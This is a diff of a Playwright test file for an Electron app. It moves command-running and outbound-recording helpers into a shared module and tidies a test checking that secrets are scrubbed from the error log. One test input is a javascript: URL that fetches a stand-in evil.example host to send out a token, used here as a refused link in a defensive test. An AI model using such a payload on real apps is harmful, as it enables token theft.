@@ -1,15 +1,17 @@
 import { readdir } from 'node:fs/promises';
 import path from 'node:path';
-import type { ElectronApplication, Page } from '@playwright/test';
+import type { ElectronApplication } from '@playwright/test';
 import { expect, test } from './app';
 import { test as online } from './fake-jira';
 import { STORE_IDS } from '../src/shared/stores';
 import {
   assistantOn,
   openIssue,
+  outbound,
   PAGES_WITHOUT_MODEL,
   press,
   ready,
+  run,
   show,
   storedErrors,
 } from './helpers';
@@ -66,21 +68,13 @@ test('the error log keeps no secret: tokens, passwords and query strings go', as
   await ready(page);
   const before = storedErrors(folder).length;
   // Links refused, each carrying a secret: they're logged, without it.
-  await page.evaluate(async (secret) => {
-    const { commands } = (
-      window as unknown as {
-        relay: {
-          commands: { run(id: string, params: unknown): Promise<void> };
-        };
-      }
-    ).relay;
-    for (const url of [
-      `https://me:${secret}@northwind.example/login`,
-      `javascript:fetch('https://evil.example/?token=${secret}')`,
-      `file:///tmp/notes.txt?access_token=${secret}`,
-    ])
-      await commands.run('app.openExternal', { url });
-  }, SECRETS[0]);
+  const secret = SECRETS[0];
+  for (const url of [
+    `https://me:${secret}@northwind.example/login`,
+    `javascript:fetch('https://evil.example/?token=${secret}')`,
+    `file:///tmp/notes.txt?access_token=${secret}`,
+  ])
+    await run(page, 'app.openExternal', { url });
   await expect.poll(() => storedErrors(folder).length).toBe(before + 3);
   const stored = JSON.stringify(storedErrors(folder));
   for (const secret of SECRETS) expect(stored).not.toContain(secret);
@@ -305,18 +299,6 @@ test('a plugin’s code reaches nothing outside its context', async ({
   });
 });
 
-// What demo mode didn't hand the system (src/main/outbound/): links, AI
-// apps, files shown, the login item, the shortcut, notifications.
-type Outbound = { kind: string; target: string };
-
-/** What the demo kept from the system so far (`DEMO_OUTBOUND`). */
-const outbound = (app: ElectronApplication) =>
-  app.evaluate(() =>
-    (
-      globalThis as unknown as Record<string, { records(): Outbound[] }>
-    ).__relayOutbound.records(),
-  );
-
 /**
  * Every way main could hand something to the system, trapped: what reaches
  * one lands in `__systemCalls`, which must stay empty.
@@ -350,20 +332,6 @@ const trapSystem = (app: ElectronApplication) =>
 const systemCalls = (app: ElectronApplication) =>
   app.evaluate(
     () => (globalThis as unknown as { __systemCalls: string[] }).__systemCalls,
-  );
-
-/** Runs a command by id in the window, as a click or a shortcut would. */
-const run = (page: Page, id: string, params?: unknown) =>
-  page.evaluate(
-    (command) =>
-      (
-        window as unknown as {
-          relay: {
-            commands: { run(id: string, params: unknown): Promise<unknown> };
-          };
-        }
-      ).relay.commands.run(command.id, command.params),
-    { id, params },
   );
 
 test('opening anything outside the app only records it', async ({
